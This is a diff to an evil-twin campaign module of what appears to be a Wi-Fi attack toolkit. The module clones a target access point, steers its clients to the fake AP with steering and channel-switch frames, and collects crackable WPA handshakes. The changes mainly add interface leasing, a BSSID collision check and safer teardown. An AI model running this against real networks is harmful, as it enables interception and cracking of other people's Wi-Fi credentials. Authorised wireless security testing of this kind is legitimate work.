@@ -18,6 +18,7 @@ from wifit3.dot11.rsn import SAE_AKM_SUITES
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
 from wifit3.models import AccessPoint
 from wifit3.wlan.array import WlanArray
+from wifit3.wlan.lease import Lease
 from wifit3.campaigns.campaign import Campaign
 from wifit3.campaigns.eviltwin.fake_ap import FakeAP
 from wifit3.campaigns.eviltwin.punter import Punter, PuntMode, BURST_SIZE, FRAME_GAP_SEC
@@ -25,6 +26,7 @@ from wifit3.campaigns.eviltwin.punter import Punter, PuntMode, BURST_SIZE, FRAME
 logger = logging.getLogger(__name__)
 
 _POLL_SEC = 0.25
+_COLLISION_CHECK_SEC = 2.0
 
 
 def csa_target_channel(ap_channel: int, preferred: Optional[int] = None) -> int:
@@ -120,6 +122,9 @@ class EvilTwinCampaign(Campaign):
         self.tsf_zero = target.last_beacon_time - target_tsf / 1_000_000
         self.punter = self._make_punter(evil_input, target.bssid)
         self.fakeap: Optional[FakeAP] = None
+        self.twin_lease: Optional[Lease] = None
+        self.punt_lease: Optional[Lease] = None
+        self.error: Optional[str] = None
         self.captured = False
         self.captures_before_start: set[tuple[str, str, bytes]] = set()
 
@@ -132,6 +137,19 @@ class EvilTwinCampaign(Campaign):
 
     async def _loop(self) -> None:
         self.captures_before_start = self._crackable_captures()
+        async with self.array.lease(iface=self.twin_iface, channel=self.twin_channel, active_monitor=False):
+            collides = await self.array.wait_until(self._twin_bssid_collides, _COLLISION_CHECK_SEC)
+        if collides:
+            self.error = f"{self.twin_bssid} already beaconing on CH {self.twin_channel}"
+            return
+        self.twin_lease = self.array.lease(iface=self.twin_iface, channel=self.twin_channel,
+                                           fake_mac=self.twin_bss.bssid, bssid=self.twin_bss.bssid,
+                                           register_mac=False)
+        await self.twin_lease.acquire()
+        if self.punt_iface is not self.twin_iface:
+            self.punt_lease = self.array.lease(iface=self.punt_iface, channel=self.target_channel,
+                                               active_monitor=False)
+            await self.punt_lease.acquire()
         self.fakeap = FakeAP(self.twin_iface, self.twin_bss, self.tsf_zero,
                              rx_source=self.twin_iface,
                              record_m1=self.array.record_injected_eapol)
@@ -141,9 +159,6 @@ class EvilTwinCampaign(Campaign):
             self.array.mark_evil_twin(self.twin_bssid)
             self.array.record_injected_beacon(self.twin_beacon, self.twin_iface.name, self.twin_channel)
         await self.fakeap.start()
-        if (self.punt_iface is not self.twin_iface
-                and self.punt_iface.current_channel != self.target_channel):
-            await self.punt_iface.set_channel(self.target_channel)
 
         punted = False
         while not self.stopped:
@@ -154,6 +169,13 @@ class EvilTwinCampaign(Campaign):
                 await self.punter.punt(self.punt_iface, self._target_clients())
                 punted = True
             await self._sleep_between_bursts(self.punt_period_sec or _POLL_SEC)
+
+    def _twin_bssid_collides(self) -> bool:
+        """An AP other than our own twins beacons the twin BSSID on the twin channel."""
+        for ap in self.array.get_access_points(include_eviltwin=False):
+            if ap.bssid == self.twin_bssid and ap.channel == self.twin_channel:
+                return True
+        return False
 
     def _target_clients(self) -> list[bytes]:
         """MACs associated to the real target AP: the STAs a BTM punt steers to the twin."""
@@ -187,24 +209,29 @@ class EvilTwinCampaign(Campaign):
         return captures
 
     async def teardown(self) -> None:
-        if self.fakeap is None:
-            return
         try:
-            try:
-                await self.fakeap.stop()  # stop the WPA2 beacon + responder first
-            finally:
-                await self._csa_return()  # then announce the switch-back, uninterleaved
+            if self.fakeap is not None:
+                try:
+                    await self.fakeap.stop()  # stop the WPA2 beacon + responder first
+                finally:
+                    await self._csa_return()  # then announce the switch-back, uninterleaved
         finally:
             if self.same_bssid:
                 self.array.stop_ignoring_stray_beacons(self.twin_bssid)
-            await self.twin_iface.set_channel(self.target_channel)
+            if self.punt_lease is not None:
+                await self.punt_lease.release()
+            if self.twin_lease is not None:
+                await self.twin_lease.release()
 
     async def _csa_return(self) -> None:
         """CSA the twin-channel clients back to the target's channel, counting down to the switch."""
         if self.twin_channel == self.target_channel:
             return
-        for count in range(BURST_SIZE - 1, -1, -1):
-            tsf = int((time.monotonic() - self.tsf_zero) * 1_000_000)   # the twin BSS's own clock
-            switch = ChannelSwitch(self.target_channel, count)
-            await self.twin_iface.send_no_wait(build_beacon(self.twin_bss, tsf, switch))
-            await asyncio.sleep(FRAME_GAP_SEC)
+        try:
+            for count in range(BURST_SIZE - 1, -1, -1):
+                tsf = int((time.monotonic() - self.tsf_zero) * 1_000_000)   # the twin BSS's own clock
+                switch = ChannelSwitch(self.target_channel, count)
+                await self.twin_iface.send_no_wait(build_beacon(self.twin_bss, tsf, switch))
+                await asyncio.sleep(FRAME_GAP_SEC)
+        except Exception:
+            logger.exception("EvilTwin: CSA back to CH %d failed on %s", self.target_channel, self.twin_iface.name)
